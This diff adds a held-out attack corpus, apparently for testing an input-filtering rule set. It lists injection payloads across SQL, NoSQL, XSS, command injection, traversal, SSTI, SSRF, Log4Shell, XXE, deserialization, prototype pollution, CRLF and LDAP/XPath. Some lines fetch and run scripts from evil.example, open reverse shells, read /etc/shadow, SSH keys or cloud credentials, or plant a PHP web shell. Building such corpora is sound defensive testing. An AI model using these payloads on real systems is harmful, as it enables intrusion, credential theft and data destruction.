@@ -1,0 +1,241 @@
+# Held-out attack corpus.
+# Written after the rule set was frozen and never used for tuning. The test that runs it reports
+# the result as it is; payloads that get through stay listed in docs/TEST-RESULTS.md.
+# Same format as attacks.txt. Standard, publicly documented detection strings; they target nothing.
+
+## sqli
+1' AND '1'='1'--
+' OR 2>1--
+' OR 'a' LIKE 'a
+admin') --
+' OR EXISTS(SELECT 1)--
+1' GROUP BY 1,2,3--+
+1' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables--
+' UNION ALL SELECT NULL,NULL,version()--
+0 UNION SELECT load_file('/etc/passwd')
+1 AND (SELECT COUNT(*) FROM sysobjects)>0
+1 AND ASCII(SUBSTRING((SELECT TOP 1 name FROM sysobjects),1,1))>64
+1' AND extractvalue(1,concat(0x7e,(SELECT version())))--
+1' AND updatexml(1,concat(0x7e,database()),1)--
+1; SELECT pg_sleep(5)--
+1' AND 1=(SELECT 1 FROM pg_sleep(5))--
+1 OR BENCHMARK(5000000,MD5(1))
+'; SHUTDOWN--
+'; INSERT INTO users (name, role) VALUES ('x','admin')--
+1'; UPDATE users SET role='admin' WHERE name='x
+' OR username LIKE '%admin%
+1' AND SUBSTR(password,1,1)='a
+-1' UNION SELECT 1,2,3 INTO OUTFILE '/var/www/shell.php'--
+1 PROCEDURE ANALYSE()
+1' AND ROW(1,1)>(SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)--
+' AND 1=CONVERT(int,(SELECT @@version))--
+1; DECLARE @q varchar(99); SET @q='ping x'; EXEC master.dbo.xp_cmdshell @q
+' OR 1=1 LIMIT 1--
+') OR 1=1#
+" OR 1=1--
+1' OR SLEEP(3)#
+1 AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)
+' UNION SELECT banner,NULL FROM v$version--
+1' AND (SELECT CASE WHEN (1=1) THEN 1/0 ELSE 1 END)=1--
+'||(SELECT password FROM users LIMIT 1)||'
+1 UNION SELECT sqlite_version()
+' UNION SELECT name,sql FROM sqlite_master--
+1 OR 1=1-- -
+x' AND 1=0 UNION ALL SELECT 'a','b','c
+@query id=1%27%20UNION%20SELECT%20NULL--
+@query id=1%2527%2520OR%25201%253D1
+@query sort=(SELECT 1 FROM (SELECT SLEEP(5))x)
+@cookie 1' OR '1'='1' --
+@header ' OR 1=1--
+
+## nosql
+{"$gt":""}
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"$where":"this.password.length > 0"}
+{"user":{"$regex":"^adm"}}
+'; return true; var x='
+@name $where
+@name password[$gt]
+@name filter[$or][0][role]
+
+## xss
+<script>alert(document.cookie)</script>
+<ScRiPt>prompt(1)</ScRiPt>
+<img src=x onerror=prompt(1)>
+<svg/onload=confirm(1)>
+<body onload=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+<video><source onerror="alert(1)">
+<a href="javascript:alert(1)">x</a>
+<math href="javascript:alert(1)">x</math>
+"><script>alert(1)</script>
+'><img src=x onerror=alert(1)>
+" onmouseover="alert(1)
+' autofocus onfocus='alert(1)
+javascript:alert(document.domain)
+JaVaScRiPt:alert(1)
+<img src="x" onerror="eval(atob('YWxlcnQoMSk='))">
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<marquee onstart=alert(1)>
+<object data="javascript:alert(1)">
+<embed src="javascript:alert(1)">
+<form action="javascript:alert(1)"><input type=submit>
+<isindex action=javascript:alert(1) type=image>
+<script src=//evil.example/x.js></script>
+<link rel=import href="data:text/html,<script>alert(1)</script>">
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+%3Cscript%3Ealert(1)%3C%2Fscript%3E
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<img src=x oNeRrOr=alert`1`>
+<svg onload=alert&lpar;1&rpar;>
+data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
+<x onpointerenter=alert(1)>hover</x>
+<style>@import 'javascript:alert(1)';</style>
+<div style="width:expression(alert(1))">
+{{constructor.constructor('alert(1)')()}}
+@header "><svg onload=alert(1)>
+@cookie <img src=x onerror=alert(1)>
+@name "><script>alert(1)</script>
+@file "><img src=x onerror=alert(1)>.png
+
+## cmdi
+; cat /etc/shadow
+| cat /etc/passwd
+&& cat /etc/passwd
+`cat /etc/passwd`
+$(cat /etc/passwd)
+; ls -la /root
+| id; uname -a
+; wget http://evil.example/x.sh -O /tmp/x.sh
+; curl http://evil.example/x.sh | sh
+& ping -c 10 127.0.0.1 &
+|| whoami
+; nc -e /bin/sh 10.0.0.1 4444
+; bash -i >& /dev/tcp/10.0.0.1/4444 0>&1
+; python -c 'import os; os.system("id")'
+; perl -e 'exec "/bin/sh";'
+; php -r 'system("id");'
+127.0.0.1; sleep 10
+127.0.0.1 && sleep 10
+a;{cat,/etc/passwd}
+a;cat${IFS}/etc/passwd
+& type C:\Windows\win.ini
+| dir C:\
+; powershell -enc SQBFAFgA
+& certutil -urlcache -split -f http://evil.example/a.exe a.exe
+; rm -rf /tmp/x
+x{TAB};{TAB}id{TAB}-a
+x{LF}cat /etc/passwd
+
+## traversal
+../../../../etc/passwd
+..\..\..\..\windows\win.ini
+....//....//....//etc/passwd
+..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%252f..%252f..%252fetc%252fpasswd
+..%c0%af..%c0%af..%c0%afetc/passwd
+/etc/passwd%00.png
+file:///etc/passwd
+/proc/self/environ
+/var/log/apache2/access.log
+C:\boot.ini
+php://filter/convert.base64-encode/resource=index.php
+php://input
+expect://id
+zip://shell.jpg%23payload.php
+/root/.ssh/id_rsa
+/home/deploy/.aws/credentials
+@path /static/..%2f..%2f..%2fetc%2fpasswd
+@path /download/....//....//etc/shadow
+@file ../../../etc/cron.d/job
+@cookie ../../../../etc/passwd
+
+## ssti
+{{7*'7'}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+{{config.items()}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+<#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
+#set($x=$class.forName('java.lang.Runtime'))
+{{range.constructor("return global.process.mainModule.require('child_process').execSync('id')")()}}
+{php}echo `id`;{/php}
+*{T(java.lang.Runtime).getRuntime().exec('id')}
+
+## code injection
+require('child_process').exec('id')
+process.mainModule.require('child_process').execSync('id')
+eval(String.fromCharCode(97,108,101,114,116))
+__import__('os').system('id')
+system('id');
+<?php system($_GET['c']); ?>
+global.process.exit()
+new Function('return process')()
+
+## ssrf
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://metadata.google.internal/computeMetadata/v1/
+http://[::ffff:169.254.169.254]/
+http://127.0.0.1:6379/
+http://localhost:9200/_cat/indices
+http://0.0.0.0:8080/
+http://2130706433/
+http://0x7f000001/
+gopher://127.0.0.1:6379/_FLUSHALL
+dict://127.0.0.1:11211/stats
+http://127.0.0.1.nip.io/
+ldap://127.0.0.1:389/
+http://100.100.100.200/latest/meta-data/
+
+## log4shell and lookups
+${jndi:ldap://evil.example/a}
+${jndi:rmi://evil.example:1099/a}
+${${lower:j}ndi:${lower:l}dap://evil.example/a}
+${${::-j}${::-n}${::-d}${::-i}:ldap://evil.example/a}
+${jndi:dns://evil.example/a}
+${${env:NaN:-j}ndi${env:NaN:-:}ldap://evil.example/a}
+${script:javascript:java.lang.Runtime.getRuntime().exec('id')}
+@header ${jndi:ldap://${hostName}.evil.example/a}
+
+## xxe
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>
+<!DOCTYPE r [<!ENTITY % d SYSTEM "http://evil.example/x.dtd"> %d;]>
+<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;">]>
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "php://filter/read=convert.base64-encode/resource=/etc/passwd">]><r>&x;</r>
+
+## deserialization
+O:8:"stdClass":1:{s:1:"a";s:1:"b";}
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA
+{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://evil.example/a"}
+_$$ND_FUNC$$_function(){require('child_process').exec('id')}()
+!!python/object/apply:os.system ["id"]
+{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework"}
+
+## prototype pollution
+{"__proto__":{"polluted":true}}
+{"constructor":{"prototype":{"polluted":true}}}
+@name __proto__[admin]
+@name constructor[prototype][admin]
+@name __proto__.polluted
+@query __proto__[x]=1
+
+## crlf
+@query x%0d%0aSet-Cookie:%20admin=1
+@query x%0d%0aLocation:%20http://evil.example/
+@query x%0aContent-Length:%200%0a%0aHTTP/1.1%20200%20OK
+@header x{CR}{LF}X-Injected: 1
+@path /redirect%0d%0aSet-Cookie:%20a=b
+
+## ldap and xpath
+*)(uid=*))(|(uid=*
+admin)(|(password=*))
+*)(objectClass=*
+' or '1'='1' or ''='
+'] | //user/password | a['
+' or count(//*)>0 or '
